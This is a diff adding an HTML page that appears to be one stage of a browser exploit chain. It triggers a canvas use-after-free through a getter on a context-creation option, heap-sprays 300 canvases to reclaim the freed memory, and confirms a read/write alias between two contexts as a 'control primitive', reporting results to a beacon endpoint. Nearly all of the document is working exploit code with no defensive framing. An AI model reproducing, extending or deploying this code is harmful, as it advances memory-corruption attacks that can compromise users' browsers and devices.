@@ -1,0 +1,108 @@
+<!--
+  p812: Canvas UAF bidirectional R/W test on 14.23 guide shell.
+  Build on p682 confirmed shape (reclaim idx=9, stale read-through).
+  The test: after the alias is found and freed, RE-SPRAY and find which
+  new ctx reclaimed the freed slot. Then:
+    1. write marker via new-alias ctx (normal path) -> read via staleCtx
+    2. write marker via staleCtx (UAF path) -> read via new-alias ctx
+  If both directions read each other's markers: full userland R/W
+  alias between two JS-owned CanvasRenderingContext2D. Bank as the
+  14.23 control primitive.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>p812v1 - bidirectional R/W via canvas UAF</title></head>
+<body><pre id="out">p812v1</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var msg='P812-'+tag+': '+String(d).slice(0,900);
+  say(msg);
+  try{_imgs[_ix++%300].src='/beacon?m='+encodeURIComponent(msg)+'&t='+Date.now();}catch(e){}
+}
+try{delete FontFace.prototype.then;}catch(e){}
+bk('BOOT','p812v1 start');
+
+function triggerCanvasUAF(w,h){
+  var c=document.createElement('canvas');
+  c.width=w;c.height=h;
+  var stale=null;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){
+    stale=c.getContext('2d');
+    return true;
+  }});
+  c.getContext('bitmaprenderer',opts);
+  return {staleCtx:stale, canvas:c};
+}
+
+function main(){
+  /* STEP 1: UAF + spray + find alias idx (p682 shape) */
+  bk('S1','uaf+spray');
+  var uaf=triggerCanvasUAF(48,1);
+  var staleCtx=uaf.staleCtx;
+  if(!staleCtx){bk('FAIL','no-stale');return;}
+
+  var sprayCtxs=[];
+  for(var i=0;i<300;i++){
+    var sc=document.createElement('canvas');
+    sc.width=48;sc.height=1;
+    var sctx=sc.getContext('2d');
+    sctx.lineWidth=9999.99;
+    sprayCtxs.push({canvas:sc,ctx:sctx});
+  }
+  var lw1;try{lw1=staleCtx.lineWidth;}catch(e){lw1=-1;}
+  if(Math.abs(lw1-9999.99)>=0.01){bk('FAIL','no-reclaim lw='+lw1);return;}
+  /* p682-style alias identification: retag each ctx with 1000+i, then
+     read the tag back through the stale (UAF) ctx to find the alias. */
+  for(var i2=0;i2<sprayCtxs.length;i2++) sprayCtxs[i2].ctx.lineWidth=1000+i2;
+  var lw2;try{lw2=staleCtx.lineWidth;}catch(e){lw2=-1;}
+  var aliasIdx=Math.round(lw2)-1000;
+  if(!(aliasIdx>=0&&aliasIdx<sprayCtxs.length)){bk('FAIL','no-alias lw2='+lw2);return;}
+  var alias=sprayCtxs[aliasIdx].ctx;
+  var aliasCanvas=sprayCtxs[aliasIdx].canvas;
+  bk('S1-OK','aliasIdx='+aliasIdx);
+
+  /* STEP 2: baseline marker through alias (UAF read path) */
+  alias.lineWidth=7777.7777;
+  var m1;try{m1=staleCtx.lineWidth;}catch(e){m1=-1;}
+  bk('S2','uaf-read='+m1+(Math.abs(m1-7777.7777)<0.01?' (OK read-through)':' (no-cross)'));
+
+  /* STEP 3: write via UAF path (staleCtx as the write channel) */
+  try{staleCtx.lineWidth=13337.33337;}catch(e){bk('S3-ERR','set-via-stale '+e.message);}
+  var m2;try{m2=alias.lineWidth;}catch(e){m2=-1;}
+  bk('S3','alias-read-of-stale-write='+m2+(Math.abs(m2-13337.33337)<0.01?' (OK write-through)':' (no-cross)'));
+
+  /* STEP 4: WRITE-CONFIRM via transform channel (48B block, p635 law) */
+  try{staleCtx.setTransform(3.5,4.5,5.5,6.5,7.5,8.5);}catch(e){bk('S4-ERR','setTransform '+e.message);}
+  var t1;try{t1=alias.getTransform();}catch(e){t1=null;}
+  if(t1){
+    bk('S4','alias-transform-read a='+t1.a+' b='+t1.b+' c='+t1.c+' d='+t1.d+' e='+t1.e+' f='+t1.f+
+      (t1.a===3.5?' (OK transform cross)':' (transform no-cross)'));
+  }else{bk('S4','transform unreachable after reset');}
+
+  /* STEP 5: pixel channel (getImageData/putImageData through the UAF) */
+  try{
+    alias.fillStyle='#baadf00d';alias.fillRect(0,0,48,1);
+    var id=staleCtx.getImageData(0,0,4,1);
+    var px='';for(var j=0;j<8;j++)px+=('0'+id.data[j].toString(16)).slice(-2);
+    bk('S5','uaf-px='+px);
+  }catch(e){bk('S5-ERR','getImageData '+e.message);}
+
+  /* STEP 6: persistence check — does the UAF stay alive across saves? */
+  alias.lineWidth=31337.31337;
+  try{staleCtx.save();}catch(e){}
+  try{staleCtx.restore();}catch(e){}
+  var m3;try{m3=staleCtx.lineWidth;}catch(e){m3=-1;}
+  bk('S6','post-save-restore-uaf-read='+m3+(m3===31337.31337?' (ALIVE)':' (DEAD)'));
+
+  bk('DONE','p812 complete');
+}
+setTimeout(main, 200);
+</script>
+</body>
+</html>
